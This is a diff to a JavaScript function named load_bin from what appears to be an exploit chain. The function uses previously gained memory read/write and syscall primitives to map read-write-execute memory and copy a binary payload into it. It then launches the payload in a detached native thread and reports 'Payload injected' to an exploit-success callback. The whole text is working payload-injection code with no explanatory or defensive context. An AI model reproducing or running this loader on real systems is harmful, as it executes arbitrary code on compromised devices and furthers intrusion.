@@ -179,43 +179,20 @@ async function load_bin() {
   const payloadPath = resolvePayloadPath();
   logger.info(`Loading payload: ${payloadPath}`);
   const bin_u8 = await load_file(payloadPath);
-
   const size = bin_u8.length.alignUp(PAGE_SIZE);
-  const prot = PROT_READ | PROT_WRITE | PROT_EXEC;
-  const flags = MAP_PRIVATE | MAP_ANONYMOUS;
+  const addr = fn.mmap.invoke(0, size, PROT_READ | PROT_WRITE | PROT_EXEC, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+  if (addr.eq(-1)) throw new SyscallError(`mmap failed: ${size}`);
 
-  const entry_addr = fn.mmap.invoke(0, size, prot, flags, -1, 0);
-  logger.debug(`entry_addr: ${entry_addr}`);
-  if (entry_addr.eq(-1)) {
-    throw new SyscallError(`Unable to map memory with size ${size} !!`);
+  mem.copy(addr, bin_u8.buffer.data(), bin_u8.length);
+
+  const tid_ptr = mem.alloc(8);
+  if (fn.pthread_create.invoke(tid_ptr, 0, addr, 0)) throw new Error('pthread_create failed');
+
+  if (fn.pthread_detach) {
+    fn.pthread_detach.invoke(arw.view(tid_ptr).getBInt(0, true));
   }
 
-  mem.copy(entry_addr, bin_u8.buffer.data(), bin_u8.length);
-
-  const pthread_addr_addr = mem.alloc(8);
-
-  if (fn.pthread_create.invoke(pthread_addr_addr, 0, entry_addr, 0)) {
-    throw new Error('Unable to create bin thread !!');
-  }
-
-  const pthread_addr = arw.view(pthread_addr_addr).getBInt(0, true);
-  const pthread_id = arw.view(pthread_addr).getBInt(0, true);
-
-  logger.info(`Created bin thread with id ${pthread_id} !!`);
-
-  const ret_addr = mem.alloc(8);
-
-  if (fn.pthread_join.invoke(pthread_addr, ret_addr)) {
-    throw new Error(`Unable to join thread ${pthread_id} !!`);
-  }
-
-  const ret = arw.view(ret_addr).getInt32(0, true);
-
-  logger.info(`bin returned ${ret} !!`);
-
-  mem.free(pthread_addr_addr);
-
-  window.wobkotExploitSuccess('Payload injected');
+  window.wobkotExploitSuccess?.('Payload injected');
 }
 
 const impl_map = {
